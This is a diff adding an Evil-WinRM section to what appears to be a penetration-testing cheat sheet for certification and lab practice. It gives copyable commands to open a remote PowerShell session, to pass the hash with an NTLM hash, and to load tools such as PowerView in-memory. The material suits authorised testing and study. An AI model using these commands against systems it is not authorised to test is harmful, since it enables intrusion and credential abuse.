@@ -1,0 +1,29 @@
+<section class="tool-section" id="evil-winrm" data-category="Windows / AD">
+  <div class="section-header">
+    <div class="section-icon">👿</div>
+    <div class="section-title-wrap">
+      <div class="section-cat">Windows / Active Directory</div>
+      <h1 class="section-title">Evil-WinRM</h1>
+      <div class="section-desc">Full-featured WinRM shell for penetration testing. Built for hacking with script loading, upload/download, and pass-the-hash.</div>
+      <div class="section-badges"><span class="badge badge-oscp">OSCP</span><span class="badge badge-htb">HTB</span><span class="badge badge-cpts">CPTS</span></div>
+    </div>
+  </div>
+  <div class="card-grid">
+    <div class="cmd-card" data-cmd="evil-winrm -i 10.10.10.10 -u user -p 'password'" data-desc="Connect with password">
+      <div class="cmd-card-header"><span class="cmd-label">Connect with Password</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"evil-winrm -i 10.10.10.10 -u user -p 'password'\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">evil-winrm -i 10.10.10.10 -u user -p 'password'</div><div class="cmd-desc">Connect to WinRM (port 5985/5986). Requires user to be in Remote Management Users group or local admins. Full PowerShell session.</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="evil-winrm -i 10.10.10.10 -u user -H 'ntlmhash'" data-desc="Pass-the-hash WinRM">
+      <div class="cmd-card-header"><span class="cmd-label">⭐ Pass-The-Hash</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,\"evil-winrm -i 10.10.10.10 -u user -H 'ntlmhash'\")">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">evil-winrm -i 10.10.10.10 -u user -H 'NTLMHASH'</div><div class="cmd-desc">PTH with NTLM hash directly. No password needed. Use just the NT portion of the hash (second half of NTLM:LM format).</div></div>
+    </div>
+    <div class="cmd-card" data-cmd="evil-winrm -i 10.10.10.10 -u user -p password -s /path/to/scripts/ -e /path/to/executables/" data-desc="Load scripts and executables">
+      <div class="cmd-card-header"><span class="cmd-label">Load Scripts & Executables</span><div class="cmd-actions"><button class="cmd-btn fav-btn" onclick="toggleFav(this)">★</button><button class="cmd-btn" onclick="copyCmd(this,'evil-winrm -i 10.10.10.10 -u user -p password -s /path/to/scripts/ -e /path/to/executables/')">copy</button></div></div>
+      <div class="cmd-body"><div class="cmd-code">evil-winrm -i 10.10.10.10 -u user -p password \
+  -s /path/to/scripts/ -e /path/to/executables/
+# Then in session:
+Invoke-Script PowerView.ps1
+menu  # Shows loaded executables</div><div class="cmd-desc">Load PS scripts and EXEs from local directories. Invoke scripts directly in session. Great for loading PowerView, PowerUp, etc. in-memory.</div></div>
+    </div>
+  </div>
+</section>
